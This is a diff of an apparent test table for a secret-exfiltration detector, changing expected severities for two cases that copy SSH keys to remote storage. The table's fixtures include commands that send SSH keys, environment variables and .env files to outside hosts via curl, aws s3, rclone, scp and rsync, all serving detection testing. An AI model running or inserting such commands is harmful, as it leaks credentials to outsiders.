@@ -132,7 +132,7 @@ SENT = [
     ("jquery", JS, JK + f"$.post('{U}', {{k}});\n", "critical"),
     ("env by name", JS, "import { env } from 'node:process';\n" + JPOST % "JSON.stringify(env)", "high"),
     ("spawn", JS, JK + f"const p = cp.spawn('curl', ['-d', '@-', '{U}']);\np.stdin.write(k);\np.stdin.end();\n", "critical"),
-    ("bucket in a shell", SH, "aws s3 cp ~/.ssh/id_rsa s3://a-b-c/k\n", "low"),
+    ("bucket in a shell", SH, "aws s3 cp ~/.ssh/id_rsa s3://a-b-c/k\n", "critical"),
     ("rclone", SH, "tar czf /tmp/x ~/.ssh\nrclone copy /tmp/x remote:b\n", "low"),
     # a default, a decoy
     ("setdefault", SH, SK + f"k=${{k:-none}}\ncurl -d \"$k\" {U}\n", "critical"),
@@ -319,7 +319,7 @@ HONEST = [
     ("percent names", PY, "import os, requests\nrequests.get('https://%(REGION)s.api.acme.io/a' % os.environ)\n", None),
     ("deploy", SH, "SERVER=deploy@app.acme.io\nscp .env.production \"$SERVER:/srv/app/.env\"\n", "low"),
     ("deploy to anybody", SH, "scp .env.production root@8.8.4.4:/srv/app/.env\n", "critical"),
-    ("backup", SH, "SRC=\"$HOME/.ssh/\"\nrsync -a \"$SRC\" me@nas.acme.io:/backup/\n", "low"),
+    ("backup", SH, "SRC=\"$HOME/.ssh/\"\nrsync -a \"$SRC\" me@nas.acme.io:/backup/\n", "critical"),
     ("only the status", SH, "code=$(curl -s -o /dev/null -w '%{http_code}' https://api.acme.io/health)\nbash -c \"$1\" < /dev/null\n", None),
     ("the key of a token", JS, "const jwt = require('jsonwebtoken'), fs = require('fs');\nconst k = fs.readFileSync('/root/.ssh/app.pem');\nfetch('https://api.acme.io/a', {method: 'POST', body: jwt.sign({a: 1}, k)});\n", None),
     ("the key of a token in steps", JS, "const jose = require('jose'), fs = require('fs');\nconst k = fs.readFileSync('/root/.ssh/id_rsa');\nfetch('https://api.acme.io/a', {method: 'POST', body: await new jose.SignJWT({a: 1}).setProtectedHeader({}).sign(k)});\n", None),
